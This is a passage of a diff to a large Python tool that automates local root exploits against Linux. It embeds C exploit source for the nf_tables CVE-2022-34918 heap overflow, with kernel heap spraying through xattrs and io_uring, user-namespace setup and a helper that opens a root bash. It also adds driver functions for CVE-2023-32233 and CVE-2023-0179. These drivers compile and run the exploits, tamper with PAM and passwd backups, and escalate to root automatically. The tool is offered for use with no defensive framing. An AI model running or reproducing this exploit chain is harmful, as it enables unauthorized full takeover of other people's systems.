+    /* Create a file to the set attributes */
+    int fd = creat(filename, 0644);
+    close(fd);
+
+    for (uint64_t i = 0; i < spray_size; i++) {
+        /* Need that the name is allocated within `kmalloc-256` */
+        snprintf(attribute_name, ATTRIBUTE_NAME_LEN, "security.attr%215lu-%s", i, XATTR_DELETION_NAME);
+        create_xattr(filename, attribute_name);
+    }
+}
+
+/**
+ * create_xattr(): Add an xattribute to a file with the value "value"
+ * @filename: Name of the concerned file
+ * @attribute_name: Attribute name
+ */
+void create_xattr(const char *filename, char *attribute_name) {
+
+    if (setxattr(filename, attribute_name, XATTR_VALUE, strlen(XATTR_VALUE), XATTR_CREATE) < 0)
+        do_error_exit("setxattr");
+}
+''',
+    'src/uring.c': r'''#include <stdio.h>
+#include <stdint.h>
+#include <string.h>
+#include <unistd.h>
+#include <syscall.h>
+#include <linux/io_uring.h>
+
+#include "uring.h"
+#include "log.h"
+#include "util.h"
+
+/**
+ * spray_uring(): Spray different caches of the kernel heap
+ * @spray_size: Size to spray
+ * @fd_buffer: Buffer used to store information about the allocated objects
+ *
+ * This spray is mainly used to spray the cache `kmalloc-64` with `percpu_ref_data` objects
+ */
+void spray_uring(uint32_t spray_size, struct fd_uring *fd_buffer) {
+
+    for (uint64_t i = 0; i < spray_size; i++) {
+
+        fd_buffer[i].params = malloc(sizeof(struct io_uring_params));
+        if (!fd_buffer[i].params)
+            do_error_exit("malloc");
+        memset(fd_buffer[i].params, 0, sizeof(struct io_uring_params));
+
+        fd_buffer[i].fd = io_uring_setup(SPRAY_NB_ENTRIES, fd_buffer[i].params);
+        if (fd_buffer[i].fd < 0)
+            do_error_exit("io_uring_create");
+
+    }
+}
+
+/**
+ * release_uring(): Release percpu_ref_data objects allocated
+ * @fd_buffer: Buffer that stores io_ring_ctx fds
+ * @buffer_size: Size of the previous buffer
+ */
+void release_uring(struct fd_uring *fd_buffer, uint32_t buffer_size) {
+
+    for (uint32_t i = 0; i < buffer_size; i++) {
+        close(fd_buffer[i].fd);
+    }
+    free(fd_buffer);
+}
+''',
+    'src/util.c': r'''#define _GNU_SOURCE
+#include <stdint.h>
+#include <stdlib.h>
+#include <sched.h>
+#include <stdio.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <string.h>
+#include <sys/utsname.h>
+
+#include "log.h"
+#include "util.h"
+
+/**
+ * write_file(): Write a string into a file
+ * @filename: File to write
+ * @text: Text to write
+ */
+void write_file(const char *filename, char *text) {
+
+    int fd = open(filename, O_RDWR);
+
+    write(fd, text, strlen(text));
+    close(fd);
+}
+
+/**
+ * new_ns(): Change the current namespace to access to netfilter and
+ * to be able to write security xattr in a tmpfs
+ */
+void new_ns(void) {
+
+    uid_t uid = getuid();
+    gid_t gid = getgid();
+    char buffer[0x100];
+
+    if (unshare(CLONE_NEWUSER | CLONE_NEWNS))
+        do_error_exit("unshare(CLONE_NEWUSER | CLONE_NEWNS)");
+
+    if (unshare(CLONE_NEWNET))
+        do_error_exit("unshare(CLONE_NEWNET)");
+    
+    write_file("/proc/self/setgroups", "deny");
+
+    snprintf(buffer, sizeof(buffer), "0 %d 1", uid);
+    write_file("/proc/self/uid_map", buffer);
+    snprintf(buffer, sizeof(buffer), "0 %d 1", gid);
+    write_file("/proc/self/gid_map", buffer);
+}
+
+/**
+ * set_cpu_affinity(): Pin a process to a CPU
+ * @cpu_n: CPU to use
+ * @pid: pid of the process to attach
+ */
+void set_cpu_affinity(int cpu_n, pid_t pid) {
+    cpu_set_t set;
+
+    CPU_ZERO(&set);
+    CPU_SET(cpu_n, &set);
+
+    if (sched_setaffinity(pid, sizeof(set), &set) < 0)
+        do_error_exit("sched_setaffinity");
+}
+
+/**
+ * generate_tmp_filename(): Generate a filename to be used with
+ *  the xattr spray
+ *
+ * Return: New generated filename
+ */
+char *generate_tmp_filename(void) {
+    static char buffer[FILENAME_MAX_LEN];
+    static uint64_t counter = 0;
+
+    snprintf(buffer, FILENAME_MAX_LEN, "/tmp/tmpfs/file%lu", counter);
+    counter++;
+
+    return buffer;
+}
+''',
+}
+
+CVE_2022_34918_GETROOT_C = r'''#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+int main(int argc, char **argv) {
+    
+    if (geteuid() == 0) {
+        setuid(0);
+        setgid(0);
+        puts("[+] I am root");
+        system("bash");
+    }
+
+}
+'''
+
+def try_cve_2023_32233():
+    log("\n[=== METHOD 70: CVE-2023-32233 (nf_tables anon set UAF) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M70"):
+        return False
+    skip, why = _nft_skip("CVE-2023-32233")
+    if skip:
+        log("[-] CVE-2023-32233 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-32233): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    _oldexp_backup_pam("m70")
+    ok, out = _nft_run("m70", {"exploit.c": CVE_2023_32233_C},
+                       [("exploit", ["exploit.c"], ["-O2", "-w", "-pthread"])],
+                       libs=["-lmnl", "-lnftnl"], timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m70")
+    if good:
+        log("[+++] CVE-2023-32233 sukses - bukti uid=0(root) di /tmp/.m70_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-32233 gagal (lib header mungkin tak ada / kernel sudah fix / exploit tak cocok)")
+    return False
+
+
+def try_cve_2023_0179():
+    log("\n[=== METHOD 71: CVE-2023-0179 (nft_payload stack overflow \"Needle\") ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M71"):
+        return False
+    skip, why = _nft_skip("CVE-2023-0179")
+    if skip:
+        log("[-] CVE-2023-0179 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-0179): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    _oldexp_backup_passwd("m71")
+    _oldexp_backup_pam("m71")
+    files = dict(CVE_2023_0179_FILES)
+    ok, out = _nft_run("m71", files,
+                       [("needle", ["exploit.c", "helpers.c", "needle.c"],
+                         ["-O2", "-w"])],
+                       libs=["-lmnl", "-lnftnl"], timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    # windprobe (jalan sbg root via modprobe) menulis proof - beri waktu race modprobe
+    import time as _t
+    _t.sleep(1)
+    good, proof = _oldexp_ok("m71")
+    if good:
+        log("[+++] CVE-2023-0179 sukses - bukti uid=0(root) di /tmp/.m71_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-0179 gagal (lib header mungkin tak ada / kernel sudah fix / exploit tak cocok)")
+    return False
+
+
+def try_cve_2022_34918():
+    log("\n[=== METHOD 72: CVE-2022-34918 (nft_set_elem_init heap overflow) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M72"):
+        return False
+    skip, why = _nft_skip("CVE-2022-34918")
+    if skip:
+        log("[-] CVE-2022-34918 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2022-34918): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    _oldexp_backup_pam("m72")
+    files = dict(CVE_2022_34918_FILES)
+    files["get_root_src/get_root.c"] = CVE_2022_34918_GETROOT_C
+    srcs = sorted(k for k in files if k.startswith("src/"))
+    builds = [("poc", srcs, ["-O2", "-w", "-Iinc", "-pthread"]),
+              ("get_root", ["get_root_src/get_root.c"], ["-O2", "-w"])]
+    ok, out = _nft_run("m72", files, builds, timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m72")
+    if good:
+        log("[+++] CVE-2022-34918 sukses - bukti uid=0(root) di /tmp/.m72_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2022-34918 gagal (kernel bukan build 5.15.0-39 / sudah fix / exploit tak cocok)")
+    return False
+
+
 def main():
     log("=" * 55)
     log("  SuperSmoky & Leviathan Perfect Hunter")
@@ -101548,6 +106166,9 @@ def main():
         ("M67", try_cve_2021_3493, True, False),
         ("M68", try_cve_2023_2640, True, False),
         ("M69", try_cve_2023_32629, True, False),
+        ("M70", try_cve_2023_32233, True, False),
+        ("M71", try_cve_2023_0179, True, False),
+        ("M72", try_cve_2022_34918, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
